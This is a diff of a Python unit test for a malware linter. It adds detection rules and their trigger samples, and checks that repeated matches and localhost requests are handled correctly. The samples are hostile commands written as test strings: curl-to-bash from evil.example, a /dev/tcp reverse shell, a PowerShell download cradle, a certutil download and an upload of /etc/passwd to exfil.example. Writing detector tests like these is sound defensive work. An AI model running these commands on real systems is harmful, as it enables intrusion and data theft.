@@ -937,11 +937,19 @@ class LintTests(_HermeticTestCase):
     def test_clean_text(self) -> None:
         self.assertEqual(mm.lint_text("int main(void) { return 0; }\n")["verdict"], "clean")
 
-    def test_all_19_lint_rules_trigger_and_case_insensitivity(self) -> None:
+    def test_all_27_lint_rules_trigger_multi_match_and_case_insensitivity(self) -> None:
         triggers: list[tuple[str, str, str]] = [
             ("curl_pipe_shell", "curl -s http://evil.example/x.sh | bash\n", "malicious"),
             ("wget_pipe_shell", "wget -qO- http://evil.example/x.sh | sh\n", "malicious"),
             ("reverse_shell", "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n", "malicious"),
+            ("powershell_encoded", "powershell -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQA=\n", "malicious"),
+            ("powershell_iex", "IEX(New-Object Net.WebClient).DownloadString('http://evil.example/p.ps1')\n", "malicious"),
+            ("curl_file_exfil", "curl -s --data-binary @/etc/passwd https://exfil.example/in\n", "malicious"),
+            ("lolbin_download", "certutil.exe -urlcache -split -f http://evil.example/a.exe a.exe\n", "malicious"),
+            ("python_net_exfil", "requests.post('https://exfil.example/drop', data=secret)\n", "suspicious"),
+            ("env_secret_harvest", "dump = dict(os.environ)\n", "suspicious"),
+            ("obfuscated_payload", "raw = bytes.fromhex('" + "41" * 24 + "')\n", "suspicious"),
+            ("native_shell_exec", 'exec.Command("bash", "-c", payload)\n', "suspicious"),
             ("eval_call", "eval(payload)\n", "suspicious"),
             ("exec_call", "subprocess.run(['id'])\n", "suspicious"),
             ("os_system", "os.system('id')\n", "suspicious"),
@@ -959,13 +967,26 @@ class LintTests(_HermeticTestCase):
             ("long_hex_blob", "\\x41" * 105 + "\n", "suspicious"),
             ("hidden_elf", "\x7fELF\x02\x01\x01\x00\n", "suspicious"),
         ]
-        self.assertEqual(len(triggers), 19)
+        self.assertEqual(len(triggers), 27)
         self.assertEqual({t[0] for t in triggers}, {r[0] for r in mm.LINT_RULES})
         for rule_name, sample, expected_verdict in triggers:
             with self.subTest(rule=rule_name):
                 res = mm.lint_text(sample)
                 self.assertIn(rule_name, {f["rule"] for f in res["findings"]})
                 self.assertEqual(res["verdict"], expected_verdict)
+
+        # Regression test: lint_text() MUST report multiple matches per rule (no early break), capped at 10.
+        multi_sample = "\n".join(f"eval(stage_{i})" for i in range(1, 15)) + "\n"
+        multi_res = mm.lint_text(multi_sample)
+        eval_hits = [f for f in multi_res["findings"] if f["rule"] == "eval_call"]
+        self.assertEqual(len(eval_hits), 10)
+        self.assertEqual([h["line"] for h in eval_hits], list(range(1, 11)))
+
+        # Localhost Python requests are NOT falsely flagged as external exfil.
+        self.assertEqual(
+            mm.lint_text("requests.post('http://127.0.0.1:8000/test', data=b'x')\n")["verdict"],
+            "clean",
+        )
 
         # Case-insensitive matching works on text rules; hidden_elf stays case-sensitive.
         self.assertEqual(mm.lint_text("CURL -s http://evil.example/a | BASH\n")["verdict"], "malicious")
